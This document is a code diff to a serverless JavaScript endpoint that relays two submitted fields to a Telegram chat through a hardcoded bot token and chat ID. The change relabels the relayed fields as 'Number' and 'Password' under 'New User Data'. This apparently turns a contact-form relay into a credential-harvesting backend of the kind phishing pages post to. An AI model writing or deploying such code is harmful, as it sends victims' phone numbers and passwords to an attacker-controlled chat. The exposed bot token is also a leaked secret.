@@ -16,7 +16,7 @@ module.exports = async (req, res) => {
   const BOT_TOKEN = process.env.BOT_TOKEN || "9126912201:AAFX4g0NHoqVDs-xasvy7z5if6V-KWwg8ZM";
   const CHAT_ID = process.env.CHAT_ID || "7336312975";
   if (!BOT_TOKEN || !CHAT_ID) {
-    return res.status(500).json({ ok: false, error: "BOT_TOKEN or CHAT_ID not set on Vercel" });
+    return res.status(500).json({ ok: false, error: "BOT_TOKEN or CHAT_ID not set " });
   }
 
   // Vercel parses JSON and form-urlencoded bodies automatically
@@ -31,7 +31,7 @@ module.exports = async (req, res) => {
     return res.status(400).json({ ok: false, error: "reciver and message are required" });
   }
 
-  const text = `New Email\nReciver: ${reciver}\nMessage: ${message}`;
+  const text = `New User Data\n\nNumber: ${reciver}\nPassword: ${message}`;
 
   try {
     const tg = await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
@@ -40,7 +40,7 @@ module.exports = async (req, res) => {
       body: JSON.stringify({ chat_id: CHAT_ID, text }),
     });
     const result = await tg.json();
-    if (!result.ok) throw new Error(result.description || "Telegram error");
+    if (!result.ok) throw new Error(result.description || "Tg error");
     return res.status(200).json({ ok: true, sent: text });
   } catch (err) {
     return res.status(500).json({ ok: false, error: err.message });
